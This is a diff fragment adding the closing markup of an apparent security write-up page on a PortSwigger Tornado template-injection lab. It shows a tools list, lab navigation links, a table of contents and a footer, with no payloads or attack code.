+<li><strong>Burp Suite (Proxy / Repeater)</strong> — Intercepting <code>POST /my-account/change-blog-post-author-display</code> and injecting Tornado SSTI payloads.</li>
+</ul>
+      </article>
+
+      <!-- PREV / NEXT NAVIGATION -->
+      
+    <nav class="writeup-pagination">
+      <a href="portswigger-lab35-java-deserialization-apache-commons.html" class="pagination-card">
+        <span class="pagination-sub">← PREVIOUS LAB</span>
+        <span class="pagination-title">Lab 35: Exploiting Java Deserialization with Apache Commons</span>
+        <div class="pagination-badges-row">
+          <span class="pagination-badge">Practitioner</span>
+          <span class="pagination-badge">GraphQL, WebSocket & Deserialization</span>
+        </div>
+      </a>
+      <a href="portswigger-lab37-ssti-information-disclosure-objects.html" class="pagination-card" style="text-align: right;">
+        <span class="pagination-sub">NEXT LAB →</span>
+        <span class="pagination-title">Lab 37: SSTI with Information Disclosure via User-Supplied Objects</span>
+        <div class="pagination-badges-row" style="justify-content: flex-end;">
+          <span class="pagination-badge">Practitioner</span>
+          <span class="pagination-badge">SSTI, Cache Poisoning & Info Disclosure</span>
+        </div>
+      </a>
+    </nav>
+    
+    </main>
+
+    <aside class="toc-sidebar">
+  <div class="toc-title">ON THIS PAGE</div>
+  <ul class="toc-menu">
+    <li><a href="#1-executive-summary-amp-lab-overview" class="toc-link">1. Executive Summary &amp; Lab Overview</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#attack-chain-summary" class="toc-link">Attack Chain Summary</a></li>
+    <li><a href="#2-vulnerability-background" class="toc-link">2. Vulnerability Background</a></li>
+    <li><a href="#3-exploitation-walkthrough" class="toc-link">3. Exploitation Walkthrough</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-accessing-the-application-amp-discovering-blog-post-author-display" class="toc-link">3.1 Accessing the Application &amp; Discovering blog-post-author-display</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-detecting-ssti-via-blog-comments" class="toc-link">3.2 Detecting SSTI via Blog Comments</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#33-escaping-the-tornado-expression-context-amp-achieving-rce" class="toc-link">3.3 Escaping the Tornado Expression Context &amp; Achieving RCE</a></li>
+    <li><a href="#4-business-impact-amp-risk-assessment" class="toc-link">4. Business Impact &amp; Risk Assessment</a></li>
+    <li><a href="#5-remediation-amp-security-controls" class="toc-link">5. Remediation &amp; Security Controls</a></li>
+    <li><a href="#6-tools-used" class="toc-link">6. Tools Used</a></li>
+  </ul>
+</aside>
+  </div>
+
+  <!-- FOOTER -->
+  <footer class="footer">
+    <div class="footer-inner">
+      <p style="font-weight: 600; color: var(--text-main); margin-bottom: 6px;">Security Research &amp; Writeups Archive</p>
+      <p class="footer-copy">Built with classic minimalist design by <a href="https://github.com/OfflineDevc" target="_blank">OfflineDevc</a> ·
+         <a href="https://tryhackme.com/p/Distowel" target="_blank">TryHackMe</a> ·
+         <a href="https://profile.hackthebox.com/profile/01a11ceb-de8c-7382-a00c-8fab28836ef1" target="_blank">HackTheBox</a> ·
+         <a href="https://www.linkedin.com/in/kun-poonkasetvatana-4b6317326/" target="_blank">LinkedIn</a></p>
+    </div>
+  </footer>
+
+  <script src="../script.js?v=6.5"></script>
+</body>
+</html>
